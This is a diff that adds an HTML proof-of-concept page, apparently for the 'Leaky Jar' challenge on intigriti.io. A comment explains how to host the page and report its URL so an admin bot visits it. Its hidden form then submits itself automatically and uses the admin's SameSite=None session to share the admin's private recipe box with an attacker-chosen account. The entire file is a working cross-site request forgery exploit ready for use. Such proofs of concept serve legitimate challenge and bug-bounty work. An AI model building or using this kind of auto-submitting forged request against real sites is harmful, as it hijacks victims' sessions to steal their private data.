@@ -1,0 +1,13 @@
+<!doctype html>
+<html><body>
+<!--
+  Leaky Jar CSRF payload.
+  Host on any public HTTPS page, then submit its URL via /submit ("Report a recipe").
+  When the admin bot opens it, admin's SameSite=None session auto-shares admin's
+  private recipe box with the account below. Change the value to YOUR account.
+-->
+<form id="f" action="https://leakyjar.intigriti.io/share" method="POST">
+  <input type="hidden" name="username" value="black0ut_poc">
+</form>
+<script>document.getElementById('f').submit();</script>
+</body></html>
